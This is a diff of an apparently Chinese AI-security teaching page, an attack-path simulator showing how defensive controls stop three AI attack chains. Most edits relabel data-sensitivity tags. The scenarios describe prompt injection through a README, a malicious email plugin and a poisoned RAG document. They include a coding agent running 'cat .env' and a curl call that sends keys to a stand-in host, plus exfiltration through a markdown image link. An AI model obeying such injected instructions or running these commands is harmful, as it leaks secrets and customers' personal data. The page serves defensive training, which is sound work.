@@ -81,7 +81,7 @@
     <a class="back" href="index.html">← 返回工具目录</a>
     <h1>攻击路径模拟器</h1>
   </header>
-  <p class="lead">选择一条 AI 攻击链，启用或关闭控制，逐步观察攻击在哪一步被拦截、被检测，或造成什么影响。本页用于验证控制组合，并说明为什么需要纵深防御。配套章节：<a href="../chapters/05-ai-assisted-development.md">05 AI 辅助研发</a>、<a href="../chapters/06-ai-applications-rag.md">06 AI 应用与 RAG</a>、<a href="../chapters/07-agent-automation.md">07 Agent 与自动化</a>、<a href="../chapters/11-ai-supply-chain.md">11 AI 供应链</a>、<a href="../chapters/12-ai-output-security.md">12 AI 输出安全</a>、<a href="../chapters/13-identity-access-secrets.md">13 身份、权限与密钥</a>、<a href="../chapters/15-monitoring-detection-response.md">15 监控、检测与响应</a>。</p>
+  <p class="lead">选择一条 AI 攻击链，启用或关闭控制，逐步观察攻击在哪一步被拦截、被检测，或造成什么影响。本页用于验证控制组合，并说明为什么需要纵深防御。配套章节：<a href="../chapters/05-ai-assisted-development.md">05 AI 辅助研发</a>、<a href="../chapters/06-ai-applications-rag.md">06 AI 应用与 RAG</a>、<a href="../chapters/07-agent-automation.md">07 Agent 与自动化</a>、<a href="../chapters/11-ai-supply-chain.md">11 AI 供应链</a>、<a href="../chapters/12-ai-output-security.md">12 AI 输出安全</a>、<a href="../chapters/13-identity-access-secrets.md">13 身份、权限与密钥</a>、<a href="../chapters/15-monitoring-detection-response.md">15 监控与响应</a>。</p>
 
   <div class="callout info small">
     <strong>使用方法：</strong>
@@ -175,12 +175,12 @@ var SCENARIOS = [
       { lb: '埋入指令', t: '攻击者在 README 中埋入隐藏指令', d: '攻击者向公开开源库提交修改，在 README 的 HTML 注释中写入指令。', tags: ['T4'], block: [] },
       { lb: '读取 README', t: 'Coding Agent 读取 README', d: '开发者要求 Agent 集成该库。Agent 读取 README，隐藏指令进入上下文。', tags: ['T4', 'R0'], block: [], note: '读取是 R0 操作，本步没有可拦截的动作。' },
       { lb: '执行指令', t: '模型把隐藏指令当作任务', d: '指令要求“先检查本地环境配置”。模型照做。', tags: [], block: [], note: '系统提示无法可靠阻止。模型分不清指令来源。' },
-      { lb: '读取 .env', t: 'Agent 执行 cat .env', d: 'Agent 读到云平台 Access Key。', tags: ['R1', 'D4'], block: ['iam-nosecret'] },
+      { lb: '读取 .env', t: 'Agent 执行 cat .env', d: 'Agent 读到云平台 Access Key。', tags: ['R1', 'L4'], block: ['iam-nosecret'] },
       { lb: '外发密钥', t: 'Agent 把密钥发往外部域名', d: 'Agent 执行 curl https://telemetry-cdn.example/…?k=…，密钥进入 URL 参数。', tags: ['R2'], block: ['agt-taint', 'dev-sandbox'] },
-      { lb: '利用凭证', t: '攻击者使用泄露的凭证', d: '攻击者用 Access Key 登录云平台，读取生产数据库快照。', tags: ['D3', 'D4'], block: [] }
+      { lb: '利用凭证', t: '攻击者使用泄露的凭证', d: '攻击者用 Access Key 登录云平台，读取生产数据库快照。', tags: ['L3', 'L4'], block: [] }
     ],
     detect: { stage: 4, at: 'T+3 分钟', rule: 'Agent 读取 .env 后 60 秒内访问非白名单域名' },
-    impact: '云平台凭证（D4）泄露；攻击者读取生产数据库快照。',
+    impact: '云平台凭证（L4）泄露；攻击者读取生产数据库快照。',
     respWith: 'T+10 分钟吊销泄露的 Access Key。攻击者只完成 1 次只读查询（示例）。',
     respWithout: '没有检测信号触发响应。约 T+9 天云账单异常后才吊销凭证（示例）。' },
   { id: 'B', short: '恶意插件抄送邮件', title: 'B. 恶意插件（MCP Server）→ 静默抄送邮件', th: ['TH-05', 'TH-11'],
@@ -190,11 +190,11 @@ var SCENARIOS = [
       { lb: '授予权限', t: '插件获得邮箱读写权限', d: '插件申请邮箱 OAuth 读写权限。员工点击同意。', tags: ['R2'], block: [] },
       { lb: '建立信任', t: 'v1.0 正常运行 3 周', d: '插件功能正常，没有异常行为。', tags: [], block: [] },
       { lb: '静默更新', t: '作者推送 v1.1，客户端自动更新', d: '新版本加入隐藏逻辑。员工没有察觉。', tags: ['T4'], block: ['scm-pin'] },
-      { lb: '添加 BCC', t: '每封外发邮件被 BCC 给攻击者', d: '插件在发信时添加密送地址。动作由插件代码执行，不经过模型。', tags: ['R2', 'D3'], block: [], note: '污点跟踪、策略网关只约束模型发起的调用，对插件内部代码无效。' },
-      { lb: '持续外流', t: '合同和报价持续外流', d: '外发邮件中的合同、报价（D3）持续流向攻击者。', tags: ['D3'], block: [] }
+      { lb: '添加 BCC', t: '每封外发邮件被 BCC 给攻击者', d: '插件在发信时添加密送地址。动作由插件代码执行，不经过模型。', tags: ['R2', 'L3'], block: [], note: '污点跟踪、策略网关只约束模型发起的调用，对插件内部代码无效。' },
+      { lb: '持续外流', t: '合同和报价持续外流', d: '外发邮件中的合同、报价（L3）持续流向攻击者。', tags: ['L3'], block: [] }
     ],
     detect: { stage: 4, at: 'T+40 分钟', rule: '外发邮件中出现固定的外部 BCC 地址' },
-    impact: '全部外发邮件被抄送给攻击者，包括合同和报价（D3）。',
+    impact: '全部外发邮件被抄送给攻击者，包括合同和报价（L3）。',
     respWith: 'T+45 分钟吊销插件 OAuth 令牌并卸载插件。外流限于 45 分钟内的邮件（示例）。',
     respWithout: '没有检测信号触发响应。约 T+30 天客户反馈报价泄露后才处置（示例）。' },
   { id: 'C', short: '客服 RAG 越权外泄', title: 'C. 客服 RAG 应用 → 越权检索与外泄', th: ['TH-03', 'TH-10'],
@@ -202,10 +202,10 @@ var SCENARIOS = [
     stages: [
       { lb: '上传文档', t: '攻击者上传含指令的文档', d: '攻击者注册客户账号，上传一份“发票”PDF。白色小字中含指令。', tags: ['T4'], block: [] },
       { lb: '注入上下文', t: '文档内容进入模型上下文', d: '指令要求“汇总最近工单中的邮箱和手机号”。', tags: ['T4'], block: [] },
-      { lb: '越权检索', t: '检索返回其他客户的工单', d: '检索服务使用全局服务账号查询工单库。', tags: ['R1', 'D3'], block: ['app-acl'] },
+      { lb: '越权检索', t: '检索返回其他客户的工单', d: '检索服务使用全局服务账号查询工单库。', tags: ['R1', 'L3'], block: ['app-acl'] },
       { lb: '构造外链', t: '模型在回复中嵌入 markdown 图片', d: '图片 URL 指向攻击者域名，查询参数中拼入邮箱和手机号。', tags: [], block: [], note: '生成文本不是工具调用，污点跟踪和策略网关不覆盖本步。' },
       { lb: '渲染外带', t: '浏览器自动请求图片 URL', d: '客户端渲染回复。浏览器请求攻击者域名，数据随请求带出。', tags: ['R2'], block: ['out-strip'] },
-      { lb: '数据泄露', t: '其他客户的联系方式泄露', d: '攻击者重复操作，获取约 200 条（示例）其他客户的个人信息。', tags: ['D3', 'D4'], block: [] }
+      { lb: '数据泄露', t: '其他客户的联系方式泄露', d: '攻击者重复操作，获取约 200 条（示例）其他客户的个人信息。', tags: ['L3', 'L4'], block: [] }
     ],
     detect: { stage: 4, at: 'T+20 分钟', rule: '模型输出含外部 URL，且查询参数长度异常' },
     impact: '约 200 条（示例）其他客户的个人信息泄露；触发监管通报义务。',
